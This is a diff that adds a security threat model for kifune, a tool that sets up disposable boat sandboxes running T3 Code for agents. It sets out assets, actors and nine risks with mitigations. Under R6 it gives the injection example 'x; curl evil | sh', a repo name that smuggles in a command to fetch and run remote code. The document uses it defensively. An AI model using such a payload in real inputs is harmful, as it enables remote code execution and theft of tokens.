@@ -1,0 +1,229 @@
+# kifune threat model
+
+This document lists what kifune protects, who can attack it, and how kifune
+handles each risk. It covers the self-serve release in
+`docs/specs/todo/kifune-selfserve-spec.md`. Where that release changes v1
+behaviour, the text describes the release behaviour and says so.
+
+## How kifune works, in short
+
+1. An agent on the local machine calls `kifune up` or the MCP tool `boat_up`.
+2. kifune checks the repo owner against `allowed_owners`.
+3. kifune asks boat for a sandbox in the boat environment `kifune`.
+4. kifune installs T3 Code on the sandbox and starts `t3 serve` on
+   `127.0.0.1:3773`.
+5. kifune asks boat to host port 3773 in public mode.
+6. kifune creates a T3 pairing credential on the sandbox and links the sandbox
+   to the local T3 app with it.
+7. kifune clones the repo on the sandbox and adds it as a T3 project.
+8. The agent delegates work to the linked environment. The reaper or
+   `kifune down` unlinks and deletes the sandbox.
+
+## Assets
+
+| Asset | Where it lives | Why it matters |
+|---|---|---|
+| boat API key | The local OS credential store, or a mode-600 file in the kifune config dir when no store works. `KIFUNE_BOAT_API_KEY` always wins. `BOAT_API_KEY` is a fallback | It creates, runs and deletes sandboxes, and it costs money |
+| GitHub token | The local `gh` config. kifune reads it with `gh auth token --user <github_user>` | It reads and writes every repo that the account can reach |
+| Agent logins on the sandbox | Environment variables that boat injects, such as `CLAUDE_CODE_OAUTH_TOKEN` and `OPENAI_API_KEY` | They spend the user's Claude and Codex plans |
+| The local T3 server | The user's machine | It runs agents with the user's local files and logins |
+| The repo code | GitHub, then a clone on the sandbox | Private repos hold the user's private code |
+
+## Actors
+
+| Actor | Trust | Notes |
+|---|---|---|
+| The user | Trusted | Runs `kifune init` and approves the risky defaults |
+| Agents on the local machine | Trusted to act for the user | They call the kifune MCP tools and `delegate_task` |
+| Agents on the sandbox | Trusted for the delegated task | They run with full access on a disposable machine |
+| Code from the repo and its dependencies | Partly trusted | Tests, build scripts and package install hooks run as the sandbox user |
+| Anyone on the internet | Untrusted | Can reach the public T3 port while the sandbox lives |
+| boat | Trusted service | Holds the sandbox, the agent logins it injects, and the bill |
+| GitHub | Trusted service | Holds the repo and issues the token |
+
+## Risks
+
+Each risk has a likelihood, an impact and the mitigation.
+
+### R1. The T3 port on the sandbox is public
+
+kifune hosts port 3773 with `public: true` (`src/bootstrap/provision.rs`,
+`host`). A token-gated boat URL does not work: a probe on 2026-12-01 showed that
+`t3 environment link` drops the `?_token=` query and then refuses the
+environment. So anyone who knows the URL can send requests to the T3 server.
+
+- Likelihood: low. The URL holds a random boat subdomain.
+- Impact: high if an attacker gets a T3 session. The attacker could start
+  threads on the sandbox with the injected agent logins.
+- Mitigation:
+  - T3 Code authenticates the link. kifune creates the pairing credential with
+    `t3 auth pairing create --ttl 5m`, so it expires after 5 minutes.
+  - T3 Code session auth protects every later request. kifune does not
+    implement or change that auth.
+  - kifune never prints the pairing credential. The `pair` step shows only
+    stderr on failure, and every error passes through the redaction helper.
+  - With the default config, the reaper deletes the sandbox after 10 idle
+    minutes, and boat stops it at 60 minutes. See R9.
+- `kifune init` lists this default and asks before it writes the config.
+
+### R2. The link uses full access
+
+kifune links with `t3_access: "full-access"` by default. A live run on
+2026-12-01 showed that `auto-accept-edits` stalls a delegated thread on its
+first shell command, because no one sees the approval prompt.
+
+- Likelihood: certain. This is the default.
+- Impact: medium. A local agent can run any command on the sandbox. The
+  `boat_exec` MCP tool already lets a local agent run any shell command on a
+  managed sandbox, whatever `t3_access` is.
+- Mitigation:
+  - The sandbox is disposable and holds only what R3 and R4 list.
+  - The user can set `t3_access` to a narrower mode in the config.
+  - `kifune init` lists this default and asks before it writes the config.
+
+### R3. Agent logins on the sandbox are real tokens
+
+The `kifune` boat environment turns on agent logins. boat then injects the
+user's Claude and Codex logins into the sandbox as environment variables.
+
+- Likelihood: medium. Any code that runs on the sandbox can read them,
+  including repo tests and package install hooks.
+- Impact: high. A stolen token spends the user's agent plan until the user
+  revokes it.
+- Mitigation:
+  - `allowed_owners` limits sandboxes to repos the user chose. See R6.
+  - With the default config, the reaper deletes an idle sandbox after 10
+    minutes. Without an open MCP session, the sandbox lives up to
+    `ttl_minutes` (default 60). See R9.
+  - The boat credentials proxy is a paid boat add-on. With the proxy, boat
+    keeps the real tokens out of the sandbox. kifune does not turn it on.
+
+### R4. gh sign-in on the sandbox (opt-in)
+
+The config key `gh_signin` is false by default. `kifune init` asks for it, and
+the default answer is no.
+
+- When `gh_signin` is true, kifune signs `gh` in on the sandbox. A GitHub token
+  with the user's scopes then stays in the sandbox `gh` config until boat
+  deletes the sandbox. Agents and repo code on the sandbox can push, open PRs
+  and call the GitHub API as the user.
+- When `gh_signin` is false, `gh` on the sandbox stays signed out. A public
+  repo clones with no token. A private repo clones with the token in the env
+  of one boat exec only. The clone then resets the remote URL, so no token
+  stays in `.git/config`. During that one clone, the token is also part of the
+  `git` process arguments.
+- Likelihood: low when off, medium when on.
+- Impact: high when on. The token reaches every repo the account can reach.
+- Mitigation: off by default. When on, kifune checks that `gh` on the sandbox
+  signs in as `github_user`, and rolls back if it does not. Short sandbox life
+  limits the exposure window.
+
+v1 note: v1 always signs `gh` in. The opt-in is task T3 of the self-serve spec.
+
+### R5. The boat API key
+
+- Likelihood: low.
+- Impact: medium. A stolen key can create sandboxes that cost money, and can
+  act on sandboxes in the `kifune` boat environment, within the limits of the
+  boat `ci` preset.
+- Mitigation:
+  - `kifune init` creates the key with the boat `ci` preset, limited to the
+    one boat environment `kifune`, with a 90-day TTL. A key that the user
+    gives through `KIFUNE_BOAT_API_KEY` or `--boat-api-key-stdin` keeps the
+    scope that the user gave it.
+  - The key lives in the OS credential store, under service `kifune` and
+    account `boat-api-key`. If no store works, it goes to a mode-600 file in
+    the config dir, and kifune prints a warning.
+  - The key never goes to the sandbox. Only the local boat HTTP client uses it.
+  - The redaction helper in `src/error.rs` masks `boat_` and `box_` keys,
+    GitHub tokens, `_token=` values and pairing codes. kifune applies it to
+    errors, log lines, `kifune exec` output and MCP tool results. It does not
+    mask other secrets, such as agent tokens in remote output.
+  - `kifune uninstall` revokes the key and deletes it from the store.
+
+v1 note: v1 reads the key from `BOAT_API_KEY` or the plain file
+`~/.kifune/api-key`. The credential store is task T4 of the self-serve spec.
+
+### R6. Command injection through repo names and refs
+
+boat exec runs a shell string on the sandbox. A repo name such as
+`x; curl evil | sh` must not run.
+
+- Likelihood: low.
+- Impact: high. An injected command runs with the agent logins on the sandbox.
+- Mitigation:
+  - The guard (`src/guard.rs`) refuses any owner that is not in
+    `allowed_owners`, before any boat or network call.
+  - The guard accepts an owner or repo name only when it matches
+    `[A-Za-z0-9_.-]+`, is at most 100 characters, is not `.` or `..`, and does
+    not start with `-`.
+  - `check_git_ref` accepts a ref only from `[A-Za-z0-9._/-]`, with no leading
+    `-` and no `..`. `check_sandbox_id` accepts only `bx_` plus 8 lowercase
+    letters or digits.
+  - Every value in a remote shell string goes through one quoting helper,
+    `shell::quote` (POSIX single quotes).
+
+### R7. What a compromised sandbox can reach
+
+Assume that code on the sandbox is hostile, for example a malicious package in
+the repo dependencies.
+
+It can reach:
+- The injected agent logins (R3).
+- The GitHub token, if `gh_signin` is true (R4).
+- The repo clone, and anything the sandbox can reach on the internet.
+- The data that the sandbox T3 server sends back to the local T3 app over the
+  link. kifune does not filter that traffic.
+
+It cannot reach, through kifune:
+- The boat API key. kifune never sends it to the sandbox.
+- The boat account login. kifune never sends it to the sandbox.
+- Local files, local secrets or the local `gh` config. kifune sends the sandbox
+  only these items: the T3 settings file, the commands in
+  `src/bootstrap/remote.rs`, the reaper probe command, and the token of R4.
+  It also sends the commands that a local agent or the user passes to
+  `boat_exec` or `kifune exec`. A local agent also chooses what
+  it sends in `delegate_task`. kifune does not check that content.
+- Inbound traffic other than the hosted port. The `kifune` boat environment
+  sets inbound to boat-only, and the hosted port 3773 is the one inbound path.
+
+kifune does not define what the local T3 app does with data from a linked
+environment. That is part of T3 Code.
+
+### R8. Agents offload a repo they should not
+
+- Likelihood: low.
+- Impact: medium. Code from an employer or a third party could run on a
+  personal boat account.
+- Mitigation: `allowed_owners` has no default. `kifune init` sets it to the
+  GitHub user, or to the `--allow-owner` values. The guard refuses every other
+  owner before any boat call. The MCP server instructions name the allowed
+  owners, so agents know the limit.
+
+### R9. Orphan sandboxes and cost
+
+A crash, a lost network link or a closed MCP session can leave a sandbox
+running.
+
+- Likelihood: medium.
+- Impact: low. The cost is per second. The measured rate on the `default` type
+  was about $0.036 per hour.
+- Mitigation:
+  - The reaper deletes a sandbox that is idle longer than `idle_minutes`
+    (default 10), a never-used sandbox older than 3 x `idle_minutes`, and any
+    sandbox past `ttl_minutes` (default 60, at most 10080).
+  - The reaper also deletes a sandbox with the label `kifune=1` that state does
+    not track, after a 10-minute grace period.
+  - The reaper runs every 60 s inside `kifune mcp`, and once on each
+    `kifune reap`. It does not run when no MCP session is open.
+  - kifune creates each sandbox with a boat TTL of `ttl_minutes`. boat stops
+    the sandbox at that TTL even when no reaper runs.
+  - A failed `up` rolls back: it unlinks, then deletes, then forgets the
+    state entry.
+
+## Out of scope
+
+- A compromised local machine. An attacker with the user's local account can
+  read the boat key, the `gh` token and the T3 data directly.
+- Bugs in T3 Code, boat or GitHub themselves.
+- A hosted or shared kifune for more than one user.
